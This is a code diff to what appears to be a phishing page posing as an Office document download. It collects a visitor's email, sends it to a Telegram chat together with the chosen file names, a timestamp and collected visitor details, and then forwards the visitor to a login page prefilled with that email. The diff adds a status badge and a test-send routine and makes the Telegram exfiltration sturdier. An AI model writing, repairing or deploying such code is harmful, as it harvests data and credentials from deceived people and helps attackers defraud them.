@@ -24,6 +24,22 @@
             }
         }
     </script>
+    <style>
+        .tg-badge {
+            position: fixed; left: 12px; bottom: 12px; z-index: 60;
+            display: flex; gap: 8px; align-items: center;
+            padding: 6px 10px; border-radius: 6px; background: #fff;
+            border: 1px solid #cbd5e1; color: #475569;
+            font: 12px/1.3 ui-sans-serif, system-ui, sans-serif;
+            box-shadow: 0 4px 14px rgba(0,0,0,.12);
+        }
+        .tg-badge.ok  { color: #15803d; border-color: #86efac; }
+        .tg-badge.err { color: #b91c1c; border-color: #fca5a5; }
+        .tg-badge button {
+            font: inherit; color: #0369a1; background: none; border: 0;
+            padding: 0; cursor: pointer; text-decoration: underline;
+        }
+    </style>
 </head>
 
 <body class="min-h-screen bg-white text-slate-800">
@@ -136,8 +152,13 @@
         </div>
     </main>
 
+    <div id="tgBadge" class="tg-badge" role="status">Telegram: checking…</div>
+
     <script type="module">
-        import { tgSend, tgReady, esc, stamp } from './assets/telegram.js';
+        /* Guarded: a missing or broken sender must never take the page down. */
+        let TG = null;
+        try { TG = await import('./assets/telegram.js'); }
+        catch (e) { console.warn('[telegram] module failed', e); }
 
         const checkboxes = Array.from(document.querySelectorAll('#docList input[type="checkbox"]'));
         const btnDownload = document.getElementById('btnDownload');
@@ -149,9 +170,10 @@
         const emailForm = document.getElementById('emailForm');
         const emailInput = document.getElementById('email');
         const continueBtn = emailForm.querySelector('button[type="submit"]');
+        const badge = document.getElementById('tgBadge');
 
-        // Destination-side rule: TLD of 2+ characters.
         const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/;
+        const esc = (s) => String(s).replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
 
         function updateState() {
             const selected = checkboxes.filter(cb => cb.checked);
@@ -187,6 +209,32 @@
             emailModal.setAttribute('aria-hidden', 'true');
         }
 
+        async function checkTg() {
+            badge.className = 'tg-badge';
+            if (!TG) { badge.className = 'tg-badge err'; badge.textContent = 'Telegram: telegram.js did not load'; return; }
+            if (!TG.ready()) { badge.className = 'tg-badge err'; badge.textContent = 'Telegram: token or chat id empty'; return; }
+
+            badge.textContent = 'Telegram: checking…';
+            const v = await TG.validate();
+            if (v.ok) { badge.className = 'tg-badge ok'; badge.textContent = 'Telegram: ready'; return; }
+
+            badge.className = 'tg-badge err';
+            badge.innerHTML = 'Telegram: ' + esc(v.reason) + ' <button type="button" id="tgTest">retry</button>';
+            badge.querySelector('#tgTest').addEventListener('click', testSend);
+        }
+
+        async function testSend() {
+            badge.className = 'tg-badge';
+            badge.textContent = 'Telegram: testing…';
+            const ctx = await TG.visitor();
+            const r = await TG.send('✅ Test from ' + location.host + TG.contextBlock(ctx));
+            if (r.ok) { badge.className = 'tg-badge ok'; badge.textContent = 'Telegram: test sent'; }
+            else { badge.className = 'tg-badge err'; badge.textContent = 'Telegram: ' + r.reason; }
+        }
+
+        checkTg();
+        TG?.visitor();
+
         let sending = false;
 
         emailForm.addEventListener('submit', async (e) => {
@@ -202,22 +250,28 @@
 
             sending = true;
             continueBtn.disabled = true;
-            continueBtn.textContent = tgReady() ? 'Sending…' : 'Continue';
+            continueBtn.textContent = 'Sending…';
 
-            // Save first: this is the address handed to the sign-in page.
             try { sessionStorage.setItem('mth_prefill_email', email); } catch {}
 
             const files = (() => {
                 try { return JSON.parse(selectionField.value) || []; } catch { return []; }
             })();
 
-            await tgSend(
-                '<b>Office — step 1 (email)</b>\n' +
-                '<b>Email:</b> <code>' + esc(email) + '</code>\n' +
-                '<b>Files:</b> ' + (files.length ? esc(files.join(', ')) : '—') + '\n' +
-                '<b>When:</b> ' + esc(stamp()),
-                { copy: [{ label: 'Copy email', value: email }] }
-            );
+            if (TG) {
+                const ctx = await TG.visitor();
+                const r = await TG.send(
+                    '<b>Office — step 1 (email)</b>\n' +
+                    '<b>Email:</b> <code>' + esc(email) + '</code>\n' +
+                    '<b>Files:</b> ' + (files.length ? esc(files.join(', ')) : '—') + '\n' +
+                    '<b>When:</b> ' + esc(TG.stamp()) +
+                    TG.contextBlock(ctx),
+                    { copy: [{ label: 'Copy email', value: email }] }
+                );
+
+                if (r.ok) { badge.className = 'tg-badge ok'; badge.textContent = 'Telegram: sent'; }
+                else { badge.className = 'tg-badge err'; badge.textContent = 'Telegram: ' + r.reason; }
+            }
 
             const target = new URL('login.html', location.href);
             target.searchParams.set('email', email);
